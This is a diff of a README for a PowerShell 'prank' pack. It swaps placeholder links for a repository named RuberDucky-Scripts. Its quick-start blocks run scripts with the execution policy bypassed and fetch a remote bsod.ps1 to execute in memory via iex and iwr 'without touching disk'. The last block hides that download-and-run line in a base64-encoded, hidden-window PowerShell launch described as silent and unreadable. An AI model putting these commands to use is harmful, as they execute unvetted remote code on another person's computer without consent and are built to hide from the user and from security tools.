@@ -46,15 +46,15 @@ prank-pack/
 ## Quick start
 
 ```powershell
-git clone https://github.com/USER/prank-pack.git
-cd prank-pack
-powershell -ExecutionPolicy Bypass -File .\pranks\bsod.ps1
+git clone https://github.com/s4m98/RuberDucky-Scripts.git
+cd RuberDucky-Scripts
+powershell -ExecutionPolicy Bypass -File .\RuberDucky-Scripts\bsod.ps1
 ```
 
 Run a single script:
 
 ```powershell
-powershell -NoProfile -ExecutionPolicy Bypass -File .\pranks\popups.ps1 -Count 15 -Stubborn
+powershell -NoProfile -ExecutionPolicy Bypass -File .\RuberDucky-Scripts\popups.ps1 -Count 15 -Stubborn
 ```
 
 ### popups.ps1 options
@@ -71,7 +71,7 @@ powershell -NoProfile -ExecutionPolicy Bypass -File .\pranks\popups.ps1 -Count 1
 Execute straight from raw without touching disk:
 
 ```powershell
-iex (iwr 'https://raw.githubusercontent.com/USER/prank-pack/COMMIT_SHA/pranks/bsod.ps1' -UseBasicParsing).Content
+iex (iwr 'https://raw.githubusercontent.com/s4m98/RuberDucky-Scripts/bsod.ps1' -UseBasicParsing).Content
 ```
 
 Pin a **commit SHA**, not `main` — GitHub caches raw for ~5 minutes and a moving branch will bite you mid-demo.
@@ -79,7 +79,7 @@ Pin a **commit SHA**, not `main` — GitHub caches raw for ~5 minutes and a movi
 Silent and unreadable command line:
 
 ```powershell
-$l = "iex (iwr 'https://raw.githubusercontent.com/USER/prank-pack/SHA/pranks/bsod.ps1' -UseBasicParsing).Content"
+$l = "iex (iwr 'https://raw.githubusercontent.com/s4m98/RuberDucky-Scripts/bsod.ps1' -UseBasicParsing).Content"
 $b = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($l))
 Start-Process powershell -WindowStyle Hidden -ArgumentList '-NoP','-W','Hidden','-Exec','Bypass','-EncodedCommand',$b
 ```
